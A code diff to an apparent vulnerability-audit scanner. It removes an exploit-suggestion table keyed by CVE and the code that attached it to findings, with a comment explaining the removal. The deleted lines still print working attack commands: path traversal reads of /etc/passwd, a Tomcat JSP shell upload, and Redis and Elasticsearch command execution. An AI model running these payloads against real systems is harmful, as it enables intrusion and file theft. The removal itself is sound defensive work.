@@ -140,98 +140,6 @@ CVE_MATRIX = {
     },
 }
 
-# ── Phase 7: Auto Exploit Suggestion Database ──
-EXPLOIT_SUGGESTIONS = {
-    "CVE-2021-41773": {
-        "metasploit": "exploit/multi/http/apache_normalize_path_rce",
-        "nuclei": "http/cves/2021/CVE-2021-41773.yaml",
-        "manual": "curl -s --path-as-is 'http://TARGET/cgi-bin/.%2e/%2e%2e/%2e%2e/etc/passwd'",
-        "description": "Apache 2.4.49 path traversal — read arbitrary files or execute CGI commands.",
-        "risk": "RCE if mod_cgi is enabled; file disclosure otherwise.",
-    },
-    "CVE-2021-42013": {
-        "metasploit": "exploit/multi/http/apache_normalize_path_rce",
-        "nuclei": "http/cves/2021/CVE-2021-42013.yaml",
-        "manual": "curl -s --path-as-is 'http://TARGET/cgi-bin/%%32%65%%32%65/%%32%65%%32%65/etc/passwd'",
-        "description": "Apache 2.4.50 bypass of CVE-2021-41773 fix — RCE via double-encoded path traversal.",
-        "risk": "Remote Code Execution (RCE).",
-    },
-    "CVE-2014-0160": {
-        "metasploit": "auxiliary/scanner/ssl/openssl_heartbleed",
-        "nuclei": "ssl/CVE-2014-0160.yaml",
-        "manual": "nmap -p PORT --script ssl-heartbleed TARGET",
-        "description": "Heartbleed — read up to 64KB of server memory per request, leaking keys and credentials.",
-        "risk": "Private key extraction, session hijacking.",
-    },
-    "CVE-2017-7269": {
-        "metasploit": "exploit/windows/iis/iis_webdav_scstoragepathfromurl",
-        "manual": "nmap -p 80 --script http-iis-webdav-vuln TARGET",
-        "description": "IIS WebDAV buffer overflow — unauthenticated remote code execution.",
-        "risk": "Remote Code Execution (RCE) as SYSTEM.",
-    },
-    "CVE-2021-31166": {
-        "metasploit": "exploit/windows/http/http_sys_cve_2021_31166",
-        "manual": "curl -H 'Accept-Encoding: AAAAAAAAAAAA, *' http://TARGET/",
-        "description": "HTTP.sys wormable RCE in Windows HTTP protocol stack.",
-        "risk": "Remote Code Execution (RCE) — wormable.",
-    },
-    "CVE-2017-7494": {
-        "metasploit": "exploit/linux/samba/is_known_pipename",
-        "manual": "smbclient //TARGET/share -N -c 'put payload.so ../../payload.so'",
-        "description": "SambaCry — upload and execute shared library on writable SMB share.",
-        "risk": "Remote Code Execution (RCE) as root.",
-    },
-    "CVE-2011-2523": {
-        "metasploit": "exploit/unix/ftp/vsftpd_234_backdoor",
-        "manual": "telnet TARGET 6200  (after triggering backdoor via FTP login with ':)' suffix)",
-        "description": "vsftpd 2.3.4 backdoor — triggers command shell on port 6200.",
-        "risk": "Remote Code Execution (RCE) as root.",
-    },
-    "CVE-2015-3306": {
-        "metasploit": "exploit/unix/ftp/proftpd_modcopy_exec",
-        "manual": "nc TARGET 21 → SITE CPFR /etc/passwd → SITE CPTO /var/www/html/passwd.txt",
-        "description": "ProFTPD mod_copy allows arbitrary file copy without authentication.",
-        "risk": "Arbitrary file read/write, potential RCE.",
-    },
-    "CVE-2018-15473": {
-        "metasploit": "auxiliary/scanner/ssh/ssh_enumusers",
-        "manual": "python3 ssh_user_enum.py --userlist users.txt TARGET",
-        "description": "OpenSSH username enumeration via malformed packets.",
-        "risk": "User enumeration for targeted brute-force.",
-    },
-    "CVE-2023-38408": {
-        "metasploit": None,
-        "manual": "Check if ssh-agent forwarding is enabled: ssh -A target",
-        "description": "OpenSSH ssh-agent PKCS#11 provider RCE via crafted shared library.",
-        "risk": "Remote Code Execution via agent forwarding.",
-    },
-    "CVE-2017-12617": {
-        "metasploit": "exploit/multi/http/tomcat_jsp_upload_bypass",
-        "nuclei": "http/cves/2017/CVE-2017-12617.yaml",
-        "manual": "curl -X PUT 'http://TARGET/shell.jsp/' -d '<% Runtime.getRuntime().exec(\"id\"); %>'",
-        "description": "Apache Tomcat JSP upload bypass via PUT method with trailing slash.",
-        "risk": "Remote Code Execution (RCE).",
-    },
-    "CVE-2022-0543": {
-        "metasploit": "exploit/linux/redis/redis_debian_sandbox_escape",
-        "manual": "redis-cli -h TARGET eval 'local io_l = package.loadlib(\"/usr/lib/x86_64-linux-gnu/liblua5.1.so.0\", \"luaopen_io\"); local io = io_l(); local f = io.popen(\"id\", \"r\"); local res = f:read(\"*a\"); f:close(); return res' 0",
-        "description": "Redis Lua sandbox escape on Debian/Ubuntu.",
-        "risk": "Remote Code Execution (RCE) as redis user.",
-    },
-    "CVE-2015-1427": {
-        "metasploit": "exploit/multi/elasticsearch/script_mvel_rce",
-        "manual": "curl -X POST 'http://TARGET:9200/_search?pretty' -H 'Content-Type: application/json' -d '{\"script_fields\":{\"exp\":{\"script\":\"java.lang.Runtime.getRuntime().exec(\\\"id\\\")\"}}}'",
-        "description": "Elasticsearch Groovy scripting sandbox bypass — arbitrary code execution.",
-        "risk": "Remote Code Execution (RCE).",
-    },
-    "CVE-2018-12613": {
-        "metasploit": "exploit/multi/http/phpmyadmin_lfi_rce",
-        "manual": "curl 'http://TARGET/phpmyadmin/index.php?target=db_sql.php%253f/../../../../../../etc/passwd'",
-        "description": "phpMyAdmin Local File Inclusion — read files and potentially execute code.",
-        "risk": "LFI → Remote Code Execution.",
-    },
-}
-
 
 def _seed_entry_count():
     return sum(len(v) for versions in CVE_MATRIX.values() for v in versions.values())
@@ -602,8 +510,8 @@ def lookup_cves(service_name, service_version, banner=None):
     it does not have.
 
     Returns deep copies. The previous version handed back references into the
-    module-level matrix and then wrote an "exploit" key into them, so up to 100
-    scan threads mutated shared global state and every emitted finding aliased it.
+    module-level matrix and then annotated them, so up to 100 scan threads
+    mutated shared global state and every emitted finding aliased it.
     """
     if not service_name or not service_version:
         return []
@@ -677,21 +585,15 @@ def lookup_cves(service_name, service_version, banner=None):
         entry["version_match"] = kind
         cves.append(entry)
 
+    # No `exploit` key is attached. Findings used to carry Metasploit modules
+    # and copy-ready attack commands per CVE; this is an audit tool, and a
+    # report's reader needs the flaw and its risk, not the means to use it.
     packager = distro_packager(banner)
-    for cve_entry in cves:
-        cve_id = cve_entry.get("cve", "")
-        if cve_id in EXPLOIT_SUGGESTIONS:
-            cve_entry["exploit"] = copy.deepcopy(EXPLOIT_SUGGESTIONS[cve_id])
-        if packager:
+    if packager:
+        for cve_entry in cves:
             _qualify_distro_build(cve_entry, packager, service_name, service_version)
 
     return cves
-
-
-def lookup_exploits(cve_id):
-    """Return exploit suggestions for a given CVE ID."""
-    suggestion = EXPLOIT_SUGGESTIONS.get(cve_id)
-    return copy.deepcopy(suggestion) if suggestion else None
 
 
 # ── Advisories inferred from the operating system rather than a banner ────────
